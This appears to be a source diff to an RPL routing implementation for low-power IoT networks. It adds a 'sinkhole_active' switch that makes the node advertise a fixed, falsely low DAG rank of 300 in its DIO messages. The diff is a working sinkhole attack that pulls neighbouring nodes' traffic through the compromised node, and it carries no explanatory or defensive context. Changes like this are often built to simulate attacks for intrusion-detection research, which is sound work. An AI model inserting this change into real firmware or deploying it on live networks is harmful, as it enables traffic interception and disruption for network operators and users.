@@ -51,6 +51,7 @@
 
 #include <inttypes.h>
 #include <limits.h>
+#include <stdint.h>
 
 /* Log configuration */
 #include "sys/log.h"
@@ -62,7 +63,8 @@
 #define RPL_DIO_MOP_SHIFT 3
 #define RPL_DIO_MOP_MASK 0x38
 #define RPL_DIO_PREFERENCE_MASK 0x07
-
+uint8_t sinkhole_active = 0;
+uint16_t custom_dag_rank = 300;
 /*---------------------------------------------------------------------------*/
 static void dis_input(void);
 static void dio_input(void);
@@ -398,8 +400,12 @@ void rpl_icmp6_dio_output(uip_ipaddr_t *uc_addr) {
   buffer[pos++] = curr_instance.instance_id;
   buffer[pos++] = curr_instance.dag.version;
 
-  set16(buffer, pos,
-        rpl_get_leaf_only() ? RPL_INFINITE_RANK : curr_instance.dag.rank);
+  if (sinkhole_active) {
+    set16(buffer, pos, custom_dag_rank);
+  } else {
+    set16(buffer, pos,
+          rpl_get_leaf_only() ? RPL_INFINITE_RANK : curr_instance.dag.rank);
+  }
   pos += 2;
 
   buffer[pos] = curr_instance.dag.grounded ? RPL_DIO_GROUNDED : 0;
